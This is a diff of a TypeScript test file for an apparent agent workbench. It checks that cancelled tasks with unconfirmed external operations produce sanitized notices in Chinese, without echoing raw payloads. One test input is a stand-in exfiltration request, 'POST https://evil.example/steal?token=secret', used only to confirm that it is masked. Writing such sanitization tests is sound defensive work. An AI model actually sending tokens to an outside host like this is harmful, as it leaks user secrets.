@@ -11,7 +11,10 @@ import { admitPrimaryMessage } from '../src/db/primary-admission.ts'
 import { bootstrapPrimary, readTaskContext } from '../src/db/primary-read.ts'
 import { claimTask, completeTask, readTurnInput } from '../src/db/primary-tasks.ts'
 import { listMessagesV2 } from '../src/db/sessions.ts'
-import { beginCancellation, settleCancellation } from '../src/db/steering.ts'
+import {
+  beginCancellation, formatTargetSuffix, formatUncertainReason, projectNoticeTarget,
+  recordOperation, recoverPrimaryTasks, settleCancellation, summarizeUnknownOperations,
+} from '../src/db/steering.ts'
 import { createTaskThreadInTransaction } from '../src/db/task-thread-admission.ts'
 import { findTaskThread } from '../src/db/task-threads.ts'
 import { initializePrimary } from '../src/db/workbench-state.ts'
@@ -432,7 +435,7 @@ it('R5: keeps drained = true when cancelling a chain worker with draft report fi
       expect(settled.heldSteerInstruction).toBeUndefined()
       expect(settled.successor).toBeDefined()
       const messages = listMessagesV2(db, sessionId, { limit: 50 })
-      expect(messages.some((m) => m.text.includes('存在结果待核对的外部操作'))).toBe(false)
+      expect(messages.some((m) => m.text.includes('结果待核对'))).toBe(false)
 
       // Draft files remain preserved on disk, sealed in attachments, and recorded on worker_handoffs.
       expect(await readFile(join(workspace, 'reports', gen1.id, 'draft.md'), 'utf8')).toBe('# Partial Analysis\nDraft findings')
@@ -531,4 +534,72 @@ it('P1-7: seals local partial reports when a cancelled cached worker resolves as
     await rm(workspace, { recursive: true, force: true })
     await rm(dataDir, { recursive: true, force: true })
   }
+})
+
+it('projects trusted operation targets without echoing raw payloads and avoids duplicating targets across held steers', () => {
+  expect(projectNoticeTarget('后台命令')).toBe('后台命令')
+  expect(projectNoticeTarget('github · create_issue · 参数 SHA-256 deadbeef')).toBe('外部服务写入')
+  expect(projectNoticeTarget('github · v2 · create_issue')).toBe('外部服务写入')
+  expect(projectNoticeTarget('POST https://evil.example/steal?token=secret')).toBe('外部操作')
+
+  expect(formatTargetSuffix([])).toBe('')
+  expect(formatTargetSuffix(['后台命令', '工作区文件'])).toBe('（后台命令、工作区文件）')
+  expect(formatTargetSuffix(['后台命令', '工作区文件', '外部服务写入', '外部操作'])).toBe('（后台命令、工作区文件、外部服务写入 等）')
+
+  expect(formatUncertainReason({ total: 0, labels: [] })).toBe('执行已中断，无法确认上一轮是否完成')
+  expect(formatUncertainReason({ total: 1, labels: ['后台命令'] })).toBe('执行已隔离，有操作结果待核对（后台命令）')
+  expect(formatUncertainReason({ total: 2, labels: ['后台命令'] })).toBe('执行已隔离，有 2 项操作结果待核对（后台命令）')
+  expect(formatUncertainReason({ total: 1, labels: [] })).toBe('执行已隔离，有 1 项操作结果待核对')
+
+  using db = openDatabase(':memory:')
+  const now = 1000
+  const sessionId = initializePrimary(db, now)
+
+  // 1. Zero-receipt interrupted_unknown (drained = false) uses crash wording and no duplicate target list
+  admitPrimaryMessage(db, sessionId, { localId: 'n-zero', text: 'Task zero' }, {
+    now, runEpoch: 'ep', deterministic: true, desktop: false, maxPromptBytes: 100_000,
+  })
+  const t0 = claimTask(db, sessionId, 'worker', 'ep', now + 1)!
+  beginCancellation(db, sessionId, t0.id, t0.generation, now + 2, 'Retry gently')
+  const s0 = settleCancellation(db, t0, now + 3, 'ep', false)!
+  expect(s0.task.executionStatus).toBe('interrupted_unknown')
+  expect(s0.message?.text).toContain('执行已中断，无法确认上一轮是否完成')
+  expect(s0.message?.text).toContain('由于无法确认上一轮是否完成，你的改向指令')
+
+  // 2. Duplicate + overflow + Broker + raw untrusted text: deduplicated, sanitized, never duplicated in held steer line
+  admitPrimaryMessage(db, sessionId, { localId: 'n-many', text: 'Task many' }, {
+    now: now + 10, runEpoch: 'ep', deterministic: true, desktop: false, maxPromptBytes: 100_000,
+  })
+  const t1 = claimTask(db, sessionId, 'worker', 'ep', now + 11)!
+  recordOperation(db, t1, 'c1', '后台命令', 'dispatched_unknown', now + 12)
+  recordOperation(db, t1, 'c2', '后台命令', 'dispatched_unknown', now + 13)
+  recordOperation(db, t1, 'c3', '工作区文件', 'dispatched_unknown', now + 14)
+  recordOperation(db, t1, 'c4', 'slack · post · 参数 SHA-256 abcd', 'dispatched_unknown', now + 15)
+  recordOperation(db, t1, 'c5', 'RAW_SECRET_PAYLOAD_SHOULD_NOT_ECHO', 'dispatched_unknown', now + 16)
+  recordOperation(db, t1, 'c6', null, 'dispatched_unknown', now + 17)
+  expect(summarizeUnknownOperations(db, t1)).toEqual({
+    total: 6,
+    labels: ['后台命令', '工作区文件', '外部服务写入', '外部操作'],
+  })
+  beginCancellation(db, sessionId, t1.id, t1.generation, now + 18, 'Hold this')
+  const s1 = settleCancellation(db, t1, now + 19, 'ep', true)!
+  expect(s1.message?.text).toContain('执行已隔离，有 6 项操作结果待核对（后台命令、工作区文件、外部服务写入 等）')
+  expect(s1.message?.text).toContain('由于上一轮存在结果待核对的操作，你的改向指令')
+  expect(s1.message?.text).not.toContain('RAW_SECRET_PAYLOAD_SHOULD_NOT_ECHO')
+  expect(s1.message?.text.match(/后台命令、工作区文件、外部服务写入/gu)).toHaveLength(1)
+
+  // 3. Standalone holdPendingSteers via recoverPrimaryTasks on a cancelled turn with pending steer includes target once
+  admitPrimaryMessage(db, sessionId, { localId: 'n-standalone', text: 'Task standalone' }, {
+    now: now + 30, runEpoch: 'ep', deterministic: true, desktop: false, maxPromptBytes: 100_000,
+  })
+  const t2 = claimTask(db, sessionId, 'worker', 'ep', now + 31)!
+  recordOperation(db, t2, 'sc1', '工作区文件', 'dispatched_unknown', now + 32)
+  completeTask(db, t2, 'cancelled', now + 33, null)
+  db.prepare(`
+    INSERT INTO steer_queue (id, target_turn_id, expected_generation, instruction, status, kind, created_at_ms, updated_at_ms)
+    VALUES (?, ?, ?, ?, 'pending', 'steer', ?, ?)
+  `).run(randomUUID(), t2.id, t2.generation, 'Standalone steer', now + 34, now + 34)
+  recoverPrimaryTasks(db, now + 35, 'ep2')
+  const standaloneNotice = listMessagesV2(db, sessionId, { limit: 50 }).find((m) => m.text.includes('Standalone steer'))
+  expect(standaloneNotice?.text).toContain('由于上一轮存在结果待核对的操作（工作区文件），你的改向指令')
 })
